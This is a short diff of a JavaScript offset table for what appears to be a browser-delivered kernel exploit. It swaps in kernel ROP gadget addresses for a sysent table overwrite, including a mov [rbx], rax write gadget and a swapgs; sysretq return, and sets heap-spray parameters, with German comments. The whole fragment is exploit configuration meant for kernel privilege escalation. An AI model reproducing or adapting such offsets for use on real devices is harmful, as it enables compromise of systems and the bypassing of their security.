@@ -1,11 +1,14 @@
 window.KerOffsets = {
-    POP_RDI_RET: '0xffffffff804c0511',
-    POP_RAX_RET: '0xffffffff80008050',
-    CALL_RAX_RET: '0xffffffff8004e779',
-    SYSCALL_282_HND: '0xffffffff808cebbc',
+    // Sysent Table Target
     TARGET_WRITE: '0xffffffff81093760', 
     
-    // Massiv reduziert, um OOM zu verhindern
+    // Gadgets für Sysent Overwrite
+    POP_RAX_RET: '0xffffffff80498da9',
+    POP_RBX_RET: '0xffffffff80465641',
+    MOV_RBX_RAX_RET: '0xffffffff8048703f', // mov [rbx], rax; ret
+    SWAPGS_SYSRETQ: '0xffffffff8045fd14',  // swapgs; sysretq
+    
+    // Spray Einstellungen
     SPRAY_COUNT: 50,     
     ARRAY_ELEMENTS: 96    
 };
